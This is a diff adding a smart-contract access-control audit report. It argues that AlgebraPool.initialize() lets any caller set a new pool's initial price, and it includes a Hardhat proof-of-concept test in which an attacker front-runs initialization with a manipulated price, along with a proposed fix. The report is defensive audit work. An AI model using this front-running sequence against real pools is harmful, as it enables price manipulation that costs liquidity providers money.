@@ -1,0 +1,102 @@
+# Access Control Audit Report
+
+## Analysis
+
+After systematically analyzing each contract, function, and state variable, I identified the following access control issues:
+
+---
+
+## Issue 1: AlgebraPool.initialize() - Missing Access Control
+
+**Function:** `initialize` (AlgebraPool.sol, approximately line 880-893)
+
+```solidity
+function initialize(uint160 initialPrice) external override {
+    require(globalState.price == 0, 'AI');
+    // getTickAtSqrtRatio checks validity of initialPrice inside
+    int24 tick = TickMath.getTickAtSqrtRatio(initialPrice);
+
+    uint32 timestamp = _blockTimestamp();
+    IDataStorageOperator(dataStorageOperator).initialize(timestamp, tick);
+
+    globalState.price = initialPrice;
+    globalState.unlocked = true;
+    globalState.tick = tick;
+
+    emit Initialize(initialPrice, tick);
+}
+```
+
+**Reason:** The `initialize` function is `external` with **no access control modifier**. Anyone can call this function and set the pool's initial price, which is a critical parameter that determines the starting exchange rate between tokens. An attacker who front-runs the legitimate pool creator can:
+
+1. Set a manipulated initial price far from the true market rate
+2. Immediately profit through arbitrage when the first liquidity providers deposit at the wrong price
+3. Cause significant financial loss to legitimate users who expected a fair initialization
+
+The only guard is `require(globalState.price == 0, 'AI')`, which merely ensures the function can only be called once — but it doesn't restrict **who** can make that call.
+
+**Proof of Concept:**
+
+```javascript
+const { expect } = require("chai");
+
+describe("AlgebraPool initialize() access control PoC", function () {
+  it("Attacker can front-run pool initialization with malicious price", async function () {
+    const [deployer, attacker] = await ethers.getSigners();
+    
+    // Setup factory and deployer
+    const AlgebraPoolDeployer = await ethers.getContractFactory("AlgebraPoolDeployer");
+    const poolDeployer = await AlgebraPoolDeployer.deploy();
+    
+    const AlgebraFactory = await ethers.getContractFactory("AlgebraFactory");
+    const factory = await AlgebraFactory.deploy(poolDeployer.address, deployer.address);
+    await poolDeployer.setFactory(factory.address);
+    
+    // Deploy tokens
+    const TestERC20 = await ethers.getContractFactory("TestERC20");
+    const token0 = await TestERC20.deploy(ethers.utils.parseEther("1000000"));
+    const token1 = await TestERC20.deploy(ethers.utils.parseEther("1000000"));
+    
+    // Create pool (not yet initialized)
+    await factory.createPool(token0.address, token1.address);
+    const poolAddress = await factory.poolByPair(token0.address, token1.address);
+    const pool = await ethers.getContractAt("AlgebraPool", poolAddress);
+    
+    // Legitimate price: 1:1 ratio = 79228162514264337593543950336
+    const legitimatePrice = "79228162514264337593543950336";
+    
+    // Attacker front-runs with 10x undervalued price
+    const maliciousPrice = "7922816251426433759354395033";
+    
+    // Attacker initializes the pool with manipulated price
+    await pool.connect(attacker).initialize(maliciousPrice);
+    
+    // Verify attacker's price was set
+    const state = await pool.globalState();
+    expect(state.price.toString()).to.equal(maliciousPrice);
+    expect(state.unlocked).to.be.true;
+    
+    // Pool is now trading at manipulated rate - attacker can arbitrage
+  });
+});
+```
+
+**Recommended Fix:** Add an access control check to restrict initialization to authorized parties:
+
+```solidity
+function initialize(uint160 initialPrice) external override {
+    require(globalState.price == 0, 'AI');
+    require(msg.sender == IAlgebraFactory(factory).owner() || msg.sender == IAlgebraFactory(factory).poolDeployer(), 'only factory owner or deployer');
+    // ... rest of function
+}
+```
+
+---
+
+## Summary
+
+| # | Function | Contract | Line | Severity | Issue |
+|---|----------|----------|------|----------|-------|
+| 1 | `initialize` | AlgebraPool | ~880-893 | **High** | No access control on pool initialization; anyone can set the initial price |
+
+The `initialize` function is the most critical access control issue because the initial price is a foundational parameter for the pool. A manipulated initial price can lead to immediate and significant financial losses through arbitrage, making this a high-severity finding.
